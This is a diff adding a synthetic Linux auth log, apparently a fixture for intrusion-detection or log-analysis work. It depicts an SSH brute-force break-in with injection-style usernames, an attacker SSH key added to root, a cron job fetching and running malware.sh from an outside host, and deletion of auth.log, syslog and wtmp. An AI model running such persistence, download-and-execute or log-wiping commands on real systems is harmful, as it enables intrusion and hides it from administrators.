@@ -1,0 +1,51 @@
+2024-06-10 08:00:01 ubuntu-server CRON[1001]: pam_unix(cron:session): session opened for user root by (uid=0)
+2024-06-10 08:00:01 ubuntu-server CRON[1001]: pam_unix(cron:session): session closed for user root
+2024-06-10 08:02:14 ubuntu-server systemd-logind[743]: Removed session 12.
+2024-06-10 08:04:01 ubuntu-server sshd[1902]: Accepted publickey for admin from 192.168.1.15 port 53211 ssh2
+2024-06-10 08:04:01 ubuntu-server sshd[1902]: pam_unix(sshd:session): session opened for user admin by (uid=0)
+2024-06-10 08:05:01 ubuntu-server sshd[2001]: Connection closed by 203.0.113.50 port 33412 [preauth]
+2024-06-10 08:05:01 ubuntu-server sshd[2002]: Connection closed by 203.0.113.50 port 33414 [preauth]
+2024-06-10 08:05:02 ubuntu-server sshd[2003]: Connection closed by 203.0.113.50 port 33416 [preauth]
+2024-06-10 08:05:02 ubuntu-server sshd[2004]: Connection closed by 203.0.113.50 port 33418 [preauth]
+2024-06-10 08:05:03 ubuntu-server sshd[2005]: Connection closed by 203.0.113.50 port 33420 [preauth]
+2024-06-10 08:05:04 ubuntu-server sshd[2006]: Connection closed by 203.0.113.50 port 33422 [preauth]
+2024-06-10 08:05:05 ubuntu-server sshd[2007]: Connection closed by 203.0.113.50 port 33424 [preauth]
+2024-06-10 08:10:00 ubuntu-server sshd[2100]: Invalid user admin' OR 1=1-- from 203.0.113.50 port 40111
+2024-06-10 08:10:01 ubuntu-server sshd[2101]: Invalid user <script>alert(1)</script> from 203.0.113.50 port 40112
+2024-06-10 08:10:02 ubuntu-server sshd[2102]: Invalid user ../../../etc/passwd from 203.0.113.50 port 40113
+2024-06-10 08:10:05 ubuntu-server su[2105]: pam_unix(su:auth): authentication failure; logname=www-data uid=33 euid=0 tty=pts/0 ruser=www-data rhost=  user=root
+2024-06-10 08:15:10 ubuntu-server sshd[2200]: Failed password for invalid user ftp from 203.0.113.50 port 50001 ssh2
+2024-06-10 08:15:12 ubuntu-server sshd[2202]: Failed password for invalid user guest from 203.0.113.50 port 50002 ssh2
+2024-06-10 08:15:14 ubuntu-server sshd[2204]: Failed password for ubuntu from 203.0.113.50 port 50003 ssh2
+2024-06-10 08:15:16 ubuntu-server sshd[2206]: Failed password for ubuntu from 203.0.113.50 port 50004 ssh2
+2024-06-10 08:15:18 ubuntu-server sshd[2208]: Failed password for ubuntu from 203.0.113.50 port 50005 ssh2
+2024-06-10 08:15:20 ubuntu-server sshd[2210]: Failed password for ubuntu from 203.0.113.50 port 50006 ssh2
+2024-06-10 08:15:22 ubuntu-server sshd[2212]: Failed password for ubuntu from 203.0.113.50 port 50007 ssh2
+2024-06-10 08:15:24 ubuntu-server sshd[2214]: Failed password for ubuntu from 203.0.113.50 port 50008 ssh2
+2024-06-10 08:15:26 ubuntu-server sshd[2216]: Failed password for ubuntu from 203.0.113.50 port 50009 ssh2
+2024-06-10 08:15:28 ubuntu-server sshd[2218]: Failed password for ubuntu from 203.0.113.50 port 50010 ssh2
+2024-06-10 08:15:30 ubuntu-server sshd[2220]: Failed password for ubuntu from 203.0.113.50 port 50011 ssh2
+2024-06-10 08:15:35 ubuntu-server sshd[2222]: Accepted password for ubuntu from 203.0.113.50 port 50012 ssh2
+2024-06-10 08:15:35 ubuntu-server sshd[2222]: pam_unix(sshd:session): session opened for user ubuntu by (uid=0)
+2024-06-10 08:17:01 ubuntu-server CRON[2250]: pam_unix(cron:session): session opened for user root by (uid=0)
+2024-06-10 08:17:01 ubuntu-server CRON[2250]: pam_unix(cron:session): session closed for user root
+2024-06-10 08:20:01 ubuntu-server sudo: pam_unix(sudo:auth): authentication failure; logname=ubuntu uid=1000 euid=0 tty=/dev/pts/1 ruser=ubuntu rhost=  user=ubuntu
+2024-06-10 08:20:03 ubuntu-server sudo: pam_unix(sudo:auth): authentication failure; logname=ubuntu uid=1000 euid=0 tty=/dev/pts/1 ruser=ubuntu rhost=  user=ubuntu
+2024-06-10 08:20:05 ubuntu-server sudo:   ubuntu : TTY=pts/1 ; PWD=/home/ubuntu ; USER=root ; COMMAND=/bin/su
+2024-06-10 08:20:05 ubuntu-server su[2305]: Successful su for root by ubuntu
+2024-06-10 08:20:05 ubuntu-server su[2305]: pam_unix(su:session): session opened for user root by ubuntu(uid=0)
+2024-06-10 08:22:15 ubuntu-server sudo:     root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/bin/bash -c echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC... hacker@evil' >> /root/.ssh/authorized_keys
+2024-06-10 08:25:10 ubuntu-server sudo:     root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/crontab -e
+2024-06-10 08:25:25 ubuntu-server crontab[2410]: (root) BEGIN EDIT (root)
+2024-06-10 08:25:50 ubuntu-server crontab[2410]: (root) REPLACE (root)
+2024-06-10 08:25:50 ubuntu-server crontab[2410]: (root) END EDIT (root)
+2024-06-10 08:26:01 ubuntu-server CRON[2420]: pam_unix(cron:session): session opened for user root by (uid=0)
+2024-06-10 08:26:01 ubuntu-server CRON[2421]: (root) CMD (wget http://203.0.113.50/malware.sh -O /tmp/m.sh && bash /tmp/m.sh)
+2024-06-10 08:26:02 ubuntu-server CRON[2420]: pam_unix(cron:session): session closed for user root
+2024-06-10 08:30:01 ubuntu-server sshd[2500]: Accepted password for ubuntu from 192.168.1.100 port 60001 ssh2
+2024-06-10 08:30:01 ubuntu-server sshd[2500]: pam_unix(sshd:session): session opened for user ubuntu by (uid=0)
+2024-06-10 08:30:05 ubuntu-server sshd[2550]: Accepted password for ubuntu from 185.220.101.44 port 60002 ssh2
+2024-06-10 08:30:05 ubuntu-server sshd[2550]: pam_unix(sshd:session): session opened for user ubuntu by (uid=0)
+2024-06-10 08:35:10 ubuntu-server sudo:     root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/bin/rm -rf /var/log/auth.log
+2024-06-10 08:35:15 ubuntu-server sudo:     root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/truncate -s 0 /var/log/syslog
+2024-06-10 08:35:20 ubuntu-server sudo:     root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/bin/cat /dev/null > /var/log/wtmp
